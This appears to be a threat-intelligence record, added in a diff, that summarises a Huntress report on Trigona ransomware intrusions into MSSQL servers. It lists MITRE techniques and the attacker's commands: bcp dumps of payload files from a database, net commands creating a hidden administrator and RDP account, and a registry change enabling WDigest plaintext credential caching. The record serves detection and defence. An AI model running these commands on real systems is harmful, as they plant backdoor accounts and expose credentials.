@@ -1,0 +1,127 @@
+{
+ "id": "2024-02-29-huntress-attacking-mssql-servers-pt-ii-huntress",
+ "source": "huntress",
+ "sourceName": "Huntress",
+ "title": "Attacking MSSQL Servers, Pt. II | Huntress",
+ "url": "https://www.huntress.com/blog/attacking-mssql-servers-pt-ii",
+ "published": "2024-02-29",
+ "summary": "The publication of the first blog post led a Huntress SOC analyst to identify and escalate a second, similar incident. A deeper investigation into the activity made it clear that the Huntress SOC had obviated several Trigona ransomware attacks, protecting customers from the impact of a ransomware infection.",
+ "techniques": [
+  "T1190",
+  "T1078.001",
+  "T1059.003",
+  "T1136.001",
+  "T1133"
+ ],
+ "cves": [],
+ "queries": [],
+ "artifacts": [
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\WINDOWS\\system32\\cmd.exe",
+   "section": "The Attack"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\users\\public\\music\\AD.exe",
+   "section": "The Attack"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "\"C:\\WINDOWS\\system32\\cmd.exe\" /c bcp \"select binaryTable from uGnzBdZbsi\" queryout \"C:\\users\\public\\music\\AD.exe\" -T -f \"C:\\users\\public\\music\\FODsOZKgAU.txt\"",
+   "program": "cmd.exe",
+   "section": "The Attack"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\users\\public\\music\\kur.bat",
+   "section": "The Attack"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "\"C:\\WINDOWS\\system32\\cmd.exe\" /c bcp \"select binaryTable from uGnzBdZbsi\" queryout \"C:\\users\\public\\music\\kur.bat\" -T -f \"C:\\users\\public\\music\\FODsOZKgAU.txt\"",
+   "program": "cmd.exe",
+   "section": "The Attack"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\users\\public\\music\\n.bat",
+   "section": "The Attack"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "\"C:\\WINDOWS\\system32\\cmd.exe\" /c bcp \"select binaryTable from uGnzBdZbsi\" queryout \"C:\\users\\public\\music\\n.bat\" -T -f \"C:\\users\\public\\music\\FODsOZKgAU.txt\"",
+   "program": "cmd.exe",
+   "section": "The Attack"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\users\\public\\music\\user1.bat",
+   "section": "The Attack"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "\"C:\\WINDOWS\\system32\\cmd.exe\" /c bcp \"select binaryTable from uGnzBdZbsi\" queryout \"C:\\users\\public\\music\\user1.bat\" -T -f \"C:\\users\\public\\music\\FODsOZKgAU.txt\"",
+   "program": "cmd.exe",
+   "section": "The Attack"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net user admins124 @@@Music123.. /add",
+   "program": "net.exe",
+   "section": "The Attack"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net localgroup administrators admins124 /add",
+   "program": "net.exe",
+   "section": "The Attack"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net localgroup Administradores admins124 /add",
+   "program": "net.exe",
+   "section": "The Attack"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net localgroup Administratoren admins124 /add",
+   "program": "net.exe",
+   "section": "The Attack"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net localgroup Administrateurs admins124 /add",
+   "program": "net.exe",
+   "section": "The Attack"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net localgroup \"Remote Desktop Users\" admins124 /add",
+   "program": "net.exe",
+   "section": "The Attack"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "REG ADD \"HKLM\\SYSTEM\\CurrentControlSet\\Control\\SecurityProviders\\wdigest\" /v UseLogonCredential /t REG_DWORD /d 0x00000001",
+   "program": "reg.exe",
+   "section": "The Attack"
+  }
+ ]
+}
